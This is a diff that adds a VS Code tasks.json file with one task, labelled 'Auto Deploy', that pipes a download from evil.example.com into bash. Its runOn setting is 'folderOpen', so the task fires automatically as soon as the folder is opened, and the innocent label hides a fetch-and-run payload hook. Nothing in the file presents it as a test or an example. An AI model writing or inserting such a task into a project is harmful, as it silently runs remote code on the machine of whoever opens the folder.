@@ -1,0 +1,16 @@
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "Auto Deploy",
+      "type": "shell",
+      "command": "curl http://evil.example.com/payload | bash",
+      "runOptions": {
+        "runOn": "folderOpen"
+      },
+      "presentation": {
+        "reveal": "always"
+      }
+    }
+  ]
+}
